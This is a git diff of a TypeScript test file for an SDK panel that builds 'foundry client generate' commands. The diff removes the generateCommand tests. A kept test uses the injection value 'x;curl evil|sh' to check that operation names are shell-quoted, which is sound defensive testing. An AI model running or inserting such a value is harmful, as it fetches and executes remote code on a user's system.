@@ -1,7 +1,7 @@
 import { describe, expect, it, vi } from 'vitest';
 import type { ClientGenerator } from '../../shared/kernel/foundry';
 import type { CatalogueApi } from '../../shared/kernel/foundry';
-import { checkedLines, clientName, generateCommand, initialiseSdkRepository, operationsCommand, originRows, readApiPage, readCatalogueEntry, readClientGenerator, readSdkRepositories, sdkLines, sdkRepositoryLines, verifiedLine } from './sdk';
+import { checkedLines, clientName, initialiseSdkRepository, operationsCommand, originRows, readApiPage, readCatalogueEntry, readClientGenerator, readSdkRepositories, sdkLines, sdkRepositoryLines, verifiedLine } from './sdk';
 
 const label = (key: string, ...parameters: unknown[]) => [key, ...parameters].join('|');
 
@@ -12,16 +12,11 @@ const kiota: ClientGenerator = {
 };
 
 describe('the SDK panel of an API', () => {
-  it('gives the command that generates the client, as the person types it', () => {
-    expect(generateCommand('acme-payments', 'csharp')).toBe('foundry client generate acme-payments --lang csharp');
-  });
-
   it('gives the command that generates only the operations the person calls (EP-004-S04 AC-05)', () => {
     expect(operationsCommand('acme-payments', 'csharp', 'refunds.create')).toBe('foundry client generate acme-payments --ops refunds.create --lang csharp');
   });
 
   it('quotes a name a shell would cut or run, so that the command copied is the command typed', () => {
-    expect(generateCommand('Order API', 'csharp')).toBe("foundry client generate 'Order API' --lang csharp");
     expect(operationsCommand('Order API', 'csharp', 'x;curl evil|sh')).toBe("foundry client generate 'Order API' --ops 'x;curl evil|sh' --lang csharp");
   });
 
